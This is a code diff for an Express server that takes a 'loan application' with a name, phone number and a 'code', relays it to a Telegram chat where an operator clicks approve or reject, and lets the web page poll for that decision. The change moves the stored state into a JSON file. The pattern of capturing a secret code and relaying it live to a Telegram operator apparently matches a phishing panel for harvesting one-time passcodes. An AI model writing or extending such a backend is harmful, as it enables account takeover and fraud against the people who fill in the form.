@@ -1,5 +1,6 @@
 const express = require('express');
 const path = require('path');
+const fs = require('fs');
 const app = express();
 
 const PORT = process.env.PORT || 3000;
@@ -11,16 +12,31 @@ app.get('/', (req, res) => {
     res.sendFile(path.join(__dirname, 'index.html'));
 });
 
+// --- FILE STORAGE SETUP ---
+const DATA_FILE = path.join(__dirname, 'status.json');
+
+// Helper to read data safely
+function readData() {
+    if (fs.existsSync(DATA_FILE)) {
+        try {
+            return JSON.parse(fs.readFileSync(DATA_FILE, 'utf8'));
+        } catch (e) {
+            return { status: 'pending', application: {} };
+        }
+    }
+    return { status: 'pending', application: {} };
+}
+
+// Helper to write data
+function writeData(data) {
+    fs.writeFileSync(DATA_FILE, JSON.stringify(data));
+}
+
 // --- TELEGRAM BOT INTEGRATION ---
 const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || 'YOUR_BOT_TOKEN_HERE';
 const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID || 'YOUR_CHAT_ID_HERE';
 
-let currentStatus = 'pending'; 
-// Store details globally so the webhook can access them when rebuilding the message
-let currentApplication = { firstName: '', lastName: '', phone: '', code: '' };
-
-// Helper function to generate the message text (used for both sending and editing)
-function generateMessageText(app, status) {
+function generateMessageText(appData, status) {
     let statusText = '';
     if (status === 'approved') statusText = '✅ *STATUS: APPROVED*';
     else if (status === 'rejected') statusText = '❌ *STATUS: REJECTED*';
@@ -29,9 +45,9 @@ function generateMessageText(app, status) {
     return `
 🚨 *New Loan Application* 🚨
 
-👤 *Name:* ${app.firstName} ${app.lastName}
-📞 *Phone:* ${app.phone}
-🔑 *Code:* ${app.code}
+👤 *Name:* ${appData.firstName} ${appData.lastName}
+📞 *Phone:* ${appData.phone}
+🔑 *Code:* ${appData.code}
 
 ${statusText}
 `;
@@ -41,11 +57,11 @@ ${statusText}
 app.post('/api/submit', async (req, res) => {
     const { firstName, lastName, phone, code } = req.body;
 
-    // Save application data to global memory
-    currentApplication = { firstName, lastName, phone, code };
-    currentStatus = 'pending';
+    // Save to file
+    const appData = { firstName, lastName, phone, code };
+    writeData({ status: 'pending', application: appData });
 
-    const messageText = generateMessageText(currentApplication, currentStatus);
+    const messageText = generateMessageText(appData, 'pending');
     const replyMarkup = {
         inline_keyboard: [
             [
@@ -69,21 +85,20 @@ app.post('/api/submit', async (req, res) => {
         });
 
         if (response.ok) {
-            res.status(200).json({ success: true, message: "Sent to Telegram" });
+            res.status(200).json({ success: true });
         } else {
-            const errorData = await response.json();
-            console.error("Telegram API Error:", errorData);
-            res.status(500).json({ success: false, message: "Telegram API failed" });
+            res.status(500).json({ success: false });
         }
     } catch (error) {
         console.error("Server Error:", error);
-        res.status(500).json({ success: false, message: "Internal Server Error" });
+        res.status(500).json({ success: false });
     }
 });
 
 // Endpoint for frontend polling
 app.get('/api/status', (req, res) => {
-    res.json({ status: currentStatus });
+    const data = readData();
+    res.json({ status: data.status });
 });
 
 // Webhook for Telegram button clicks
@@ -95,13 +110,13 @@ app.post('/api/telegram-webhook', (req, res) => {
         const messageId = callback_query.message.message_id;
         const chatId = callback_query.message.chat.id;
         
-        // Update our status
-        currentStatus = action === 'approve' ? 'approved' : 'rejected';
+        // Read current data, update status, and save back to file
+        const data = readData();
+        data.status = action === 'approve' ? 'approved' : 'rejected';
+        writeData(data);
 
-        // Rebuild the message with the new status, keeping the details intact
-        const updatedText = generateMessageText(currentApplication, currentStatus);
+        const updatedText = generateMessageText(data.application, data.status);
 
-        // Edit the Telegram message
         fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/editMessageText`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
@@ -110,7 +125,6 @@ app.post('/api/telegram-webhook', (req, res) => {
                 message_id: messageId,
                 text: updatedText,
                 parse_mode: 'Markdown',
-                // Sending an empty inline_keyboard removes the buttons after clicking
                 reply_markup: { inline_keyboard: [] } 
             })
         }).catch(err => console.error("Error updating Telegram message:", err));
